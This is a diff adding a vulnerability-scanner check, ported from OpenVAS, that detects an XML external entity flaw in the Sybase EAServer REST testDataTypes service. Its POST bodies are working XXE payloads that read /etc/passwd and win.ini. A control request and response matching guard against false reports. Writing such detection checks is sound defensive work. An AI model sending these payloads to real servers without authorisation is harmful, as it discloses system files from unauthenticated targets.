@@ -1,0 +1,160 @@
+# Sybase EAServer <= 6.3.1 — XML external entity file disclosure in the REST test service (no CVE; BID 61358)
+#
+# The EAServer REST endpoint /rest/public/xml-1.0/testDataTypes parses the posted XML with external entities
+# enabled and places the content of the <stringValue> element in its reply, so a DOCTYPE that defines an entity
+# for a local file discloses that file.
+#
+# Detection (read-only, QoD 75):
+#   1. GET / must answer with a "Server: Jetty(EAServer/..." header.
+#   2. POST /rest/public/xml-1.0/testDataTypes with a DOCTYPE entity for file:///etc/passwd (then
+#      file:///windows/win.ini). The reply must be a <testDataTypesResponse> whose <stringValue> holds a passwd
+#      record (root:...:0:0:) or the win.ini section markers.
+#   3. A control request naming a file that cannot exist must not return such content, so a server that answers
+#      every request with file-like text is not reported.
+# Only a world-readable system file is read; the file content is not copied into the finding.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_sybase_easerver_61358.nasl.
+uid: 2c7e91b4-5d3a-4f08-a6e1-93b0d4c8f215
+name: "Sybase EAServer REST testDataTypes XML external entity file disclosure"
+description: |
+  The REST service of Sybase EAServer 6.3.1 and earlier processes external entities in the XML posted to
+  /rest/public/xml-1.0/testDataTypes and returns the content of the entity inside the stringValue element, which
+  lets an unauthenticated attacker read local files.
+
+  The check first requests the home page and continues only when the Server header names Jetty(EAServer/. It
+  then posts a document whose DOCTYPE defines an entity for /etc/passwd (and, if that gives nothing,
+  /windows/win.ini) and reports only when the testDataTypesResponse element carries a passwd record or win.ini
+  content. A control document naming a file that does not exist must not produce such content. Nothing is
+  written on the target.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [sybase, easerver, xxe, file-read, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/61358"
+  # OpenVAS/Greenbone NASL 2013/gb_sybase_easerver_61358.nasl
+
+steps:
+  - id: init-home
+    action: set_var
+    var_name: home
+    var_value: {status: 0, headers: {}, body: ""}
+
+  - id: init-ctrl
+    action: set_var
+    var_name: ctrl
+    var_value: {status: 0, body: ""}
+
+  - id: init-unix
+    action: set_var
+    var_name: unix
+    var_value: {status: 0, body: ""}
+
+  - id: init-win
+    action: set_var
+    var_name: win
+    var_value: {status: 0, body: ""}
+
+  - id: home
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: home
+
+  - id: gate
+    action: script
+    code: |
+      let s = "";
+      if type_of(home.headers) == "map" && home.headers.contains("server") { s = home.headers["server"]; }
+      #{ ok: stridx(s, "Jetty(EAServer/") >= 0 }
+    store_as: gate
+
+  - id: xxe-control
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "/rest/public/xml-1.0/testDataTypes"
+    condition: "gate.ok"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    headers:
+      Content-Type: "text/xml"
+    body: |
+      <?xml version="1.0" encoding="ISO-8859-1"?><!DOCTYPE foo [
+         <!ELEMENT foo ANY >
+         <!ENTITY xxe SYSTEM "file:///noctis-absent-file">]>
+      <vttest><dt><stringValue>&xxe;</stringValue><booleanValue>0</booleanValue></dt></vttest>
+    store_as: ctrl
+
+  - id: xxe-unix
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "/rest/public/xml-1.0/testDataTypes"
+    condition: "gate.ok"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    headers:
+      Content-Type: "text/xml"
+    body: |
+      <?xml version="1.0" encoding="ISO-8859-1"?><!DOCTYPE foo [
+         <!ELEMENT foo ANY >
+         <!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+      <vttest><dt><stringValue>&xxe;</stringValue><booleanValue>0</booleanValue></dt></vttest>
+    store_as: unix
+
+  - id: xxe-win
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "/rest/public/xml-1.0/testDataTypes"
+    condition: 'gate.ok && !(type_of(unix.body) == "string" && ereg("root:.*:0:0:", unix.body))'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    headers:
+      Content-Type: "text/xml"
+    body: |
+      <?xml version="1.0" encoding="ISO-8859-1"?><!DOCTYPE foo [
+         <!ELEMENT foo ANY >
+         <!ENTITY xxe SYSTEM "file:///windows/win.ini">]>
+      <vttest><dt><stringValue>&xxe;</stringValue><booleanValue>0</booleanValue></dt></vttest>
+    store_as: win
+
+  - id: check
+    action: script
+    code: |
+      let rx = "root:.*:0:0:|\\[(fonts|extensions|mci extensions|files)\\]";
+      let cb = if type_of(ctrl.body) == "string" { ctrl.body } else { "" };
+      let ub = if type_of(unix.body) == "string" { unix.body } else { "" };
+      let wb = if type_of(win.body) == "string" { win.body } else { "" };
+      let hit_u = stridx(ub, "<testDataTypesResponse>") >= 0 && ereg(rx, ub);
+      let hit_w = stridx(wb, "<testDataTypesResponse>") >= 0 && ereg(rx, wb);
+      let ctrl_hit = ereg(rx, cb);
+      #{ ok: gate.ok && !ctrl_hit && (hit_u || hit_w) }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Sybase EAServer REST testDataTypes XML external entity file disclosure"
+        description: "The Sybase EAServer REST service returned the content of a local system file (a passwd record or win.ini) through an XML external entity posted to /rest/public/xml-1.0/testDataTypes, while a control entity for a nonexistent file returned nothing, which proves unauthenticated file disclosure."
+        remediation: "Upgrade Sybase EAServer to a release that disables external entity processing in the REST service, and restrict access to the REST interface."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "POST /rest/public/xml-1.0/testDataTypes with an external entity for a system file returned that file's content in the stringValue element"
+      stop: true
